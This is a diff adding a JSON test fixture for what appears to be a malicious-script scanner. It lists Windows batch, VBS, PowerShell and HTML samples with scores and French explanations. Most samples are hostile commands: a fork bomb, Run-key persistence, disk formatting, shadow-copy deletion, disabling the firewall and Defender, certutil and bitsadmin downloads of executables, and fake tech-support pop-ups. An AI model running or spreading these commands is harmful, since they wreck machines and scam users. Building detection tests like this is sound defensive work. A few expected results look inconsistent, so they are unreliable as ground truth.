@@ -1,0 +1,262 @@
+[
+ {
+  "ext": ".bat",
+  "text": "@echo off\n:loop\nstart cmd\ngoto loop\n",
+  "score": 16,
+  "reasons": [
+   "Boucle ou répétition qui ouvre des fenêtres CMD",
+   "Le script tourne en boucle sans fin (étiquette + goto)",
+   "Motif malveillant connu : Suspicious.Batch.WindowLoop"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "@echo off\r\n:again\r\nmsg * Coucou\r\ngoto again\r\n",
+  "score": 7,
+  "reasons": [
+   "Envoie des fenêtres pop-up avec la commande msg",
+   "Le script tourne en boucle sans fin (étiquette + goto)"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "%0|%0\n",
+  "score": 16,
+  "reasons": [
+   "Bombe logique (%0|%0) : le script se multiplie jusqu'à saturer le PC",
+   "Motif malveillant connu : Suspicious.Batch.ForkBomb"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "s^t^a^r^t %0\n",
+  "score": 12,
+  "reasons": [
+   "Le script se relance lui-même (fenêtres en cascade)",
+   "Motif malveillant connu : Suspicious.Batch.SelfSpawn"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "for /l %%i in (1,1,50) do start notepad\n",
+  "score": 15,
+  "reasons": [
+   "Le script tourne en boucle sans fin (étiquette + goto)",
+   "Motif malveillant connu : Suspicious.Batch.MassSpawn",
+   "Ouvre des fenêtres en masse (for /l … start)"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "start https://example.com\nstart https://example.com\nstart https://example.com\nstart https://example.com\nstart https://example.com\nstart https://example.com",
+  "score": 4,
+  "reasons": [
+   "Ouvre de nombreux sites web automatiquement (onglets en rafale) (6 fois)"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "start notepad\nstart notepad\nstart notepad\nstart notepad\nstart notepad",
+  "score": 12,
+  "reasons": [
+   "Ouvre le Bloc-notes de façon répétée (5 ouvertures ou plus) (5 fois)",
+   "Ouvre un très grand nombre de fenêtres ou programmes (5 ouvertures ou plus) (5 fois)"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "shutdown /s /t 0\n",
+  "score": 9,
+  "reasons": [
+   "Commande d'arrêt ou de redémarrage du PC",
+   "Extinction immédiate (délai 0)"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d %~f0\ncopy %0 \"%appdata%\\x.bat\"\n",
+  "score": 23,
+  "reasons": [
+   "Ajoute un lancement automatique au démarrage de Windows",
+   "Combine une méthode de lancement automatique au démarrage",
+   "Motif malveillant connu : Suspicious.Script.Persistence",
+   "Motif malveillant connu : Suspicious.Script.Persistence",
+   "Se copie lui-même ailleurs sur le disque"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "taskkill /f /im explorer.exe\ndel /q C:\\Windows\\System32\\x\nformat d:\n",
+  "score": 17,
+  "reasons": [
+   "Arrête des processus essentiels de Windows (explorer, svchost…)",
+   "Supprime des fichiers système Windows",
+   "Tente de formater un disque"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "vssadmin delete shadows /all\nnetsh advfirewall set allprofiles state off\nnet stop windefend\n",
+  "score": 23,
+  "reasons": [
+   "Motif malveillant connu : Suspicious.Ransom.ShadowDelete",
+   "Tente d'arrêter un service de sécurité Windows",
+   "Tente de désactiver le pare-feu Windows",
+   "Tente de supprimer des copies de sauvegarde ou clichés système"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "certutil -urlcache -f http://example.com/a.exe a.exe\nbitsadmin /transfer x http://example.com/b.exe c:\\b.exe\n",
+  "score": 13,
+  "reasons": [
+   "Télécharge un fichier avec bitsadmin",
+   "Télécharge un fichier avec certutil",
+   "Télécharge un fichier exécutable ou un autre script"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "@echo off\necho Sauvegarde des photos\nxcopy \"%userprofile%\\Pictures\" E:\\backup /s /i\npause\n",
+  "score": 0,
+  "reasons": []
+ },
+ {
+  "ext": ".bat",
+  "text": "echo hello > note.txt\nstart notepad note.txt\n",
+  "score": 6,
+  "reasons": [
+   "Écrit automatiquement dans un fichier puis ouvre le Bloc-notes",
+   "Écrit automatiquement du texte dans un fichier par redirection"
+  ]
+ },
+ {
+  "ext": ".cmd",
+  "text": "rundll32 user32.dll,LockWorkStation\nattrib +h +s secret.txt\nschtasks /create /tn x /tr y\n",
+  "score": 12,
+  "reasons": [
+   "Cache des fichiers (attributs masqué + système)",
+   "Combine une méthode de lancement automatique au démarrage",
+   "Crée une tâche planifiée",
+   "Verrouille la session ou inverse les boutons de la souris"
+  ]
+ },
+ {
+  "ext": ".vbs",
+  "text": "Do\n  MsgBox \"virus\"\nLoop\n",
+  "score": 8,
+  "reasons": [
+   "Boucle de pop-up : les fenêtres réapparaissent sans fin (MsgBox / Popup)"
+  ]
+ },
+ {
+  "ext": ".vbs",
+  "text": "While True\n  CreateObject(\"WScript.Shell\").Popup \"x\"\nWend\n",
+  "score": 0,
+  "reasons": []
+ },
+ {
+  "ext": ".vbs",
+  "text": "Set s = CreateObject(\"WScript.Shell\")\ndo\n s.Run \"calc\"\n s.SendKeys \"{CAPSLOCK}\"\nloop\n",
+  "score": 11,
+  "reasons": [
+   "Fait clignoter les touches Verr. Maj / Verr. Num",
+   "Lance des programmes en boucle (WScript.Shell.Run)",
+   "Simule des frappes clavier (SendKeys)"
+  ]
+ },
+ {
+  "ext": ".vbs",
+  "text": "MsgBox \"Bonjour\"\n",
+  "score": 0,
+  "reasons": []
+ },
+ {
+  "ext": ".ps1",
+  "text": "while ($true) { [System.Windows.Forms.MessageBox]::Show('hi') }\n",
+  "score": 8,
+  "reasons": [
+   "Boucle infinie de pop-up ou de programmes (PowerShell)"
+  ]
+ },
+ {
+  "ext": ".ps1",
+  "text": "powershell -w hidden -enc AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n",
+  "score": 2,
+  "reasons": [
+   "Fenêtre PowerShell cachée"
+  ]
+ },
+ {
+  "ext": ".ps1",
+  "text": "Set-MpPreference -DisableRealtimeMonitoring $true\nStop-Computer\n",
+  "score": 13,
+  "reasons": [
+   "Commande PowerShell d’arrêt ou de redémarrage du PC",
+   "Motif malveillant connu : Suspicious.Script.DisableDefender"
+  ]
+ },
+ {
+  "ext": ".ps1",
+  "text": "Get-ChildItem | Sort-Object Length\n",
+  "score": 0,
+  "reasons": []
+ },
+ {
+  "ext": ".html",
+  "text": "<script>while(true){alert('Your computer is infected! Call Microsoft support')}</script>\n",
+  "score": 16,
+  "reasons": [
+   "Boucle infinie de pop-up (alert / window.open) : la page devient inutilisable",
+   "Demande d'appeler un faux support technique",
+   "Faux message « votre ordinateur est infecté » (arnaque au faux support technique)"
+  ]
+ },
+ {
+  "ext": ".html",
+  "text": "<script>history.pushState(null,null,'');window.onpopstate=function(){history.pushState(null,null,'')};\ndocument.body.requestFullscreen();setInterval(function(){alert(1)},500)</script>\n",
+  "score": 11,
+  "reasons": [
+   "Passe en plein écran (technique des faux écrans d'alerte)",
+   "Piège du bouton Retour (impossible de quitter la page)",
+   "Pop-up qui réapparaissent à intervalle régulier"
+  ]
+ },
+ {
+  "ext": ".html",
+  "text": "<a href=x download href='setup.exe'>x</a>\n<script>location.href='http://example.com/a.exe'</script>\n",
+  "score": 7,
+  "reasons": [
+   "Lien qui télécharge un exécutable",
+   "Redirige automatiquement vers le téléchargement d'un exécutable"
+  ]
+ },
+ {
+  "ext": ".html",
+  "text": "<h1>Mon blog</h1><p>Rien de special.</p>\n",
+  "score": 0,
+  "reasons": []
+ },
+ {
+  "ext": ".js",
+  "text": "for(var i=0;i<20;i++){window.open('http://example.com')}\n",
+  "score": 5,
+  "reasons": [
+   "Ouvre des fenêtres en boucle (window.open)"
+  ]
+ },
+ {
+  "ext": ".hta",
+  "text": "<script language=\"VBScript\">Do\nMsgBox \"x\"\nLoop</script>\n",
+  "score": 8,
+  "reasons": [
+   "Boucle de pop-up : les fenêtres réapparaissent sans fin (MsgBox / Popup)"
+  ]
+ },
+ {
+  "ext": ".bat",
+  "text": "",
+  "score": 0,
+  "reasons": []
+ }
+]
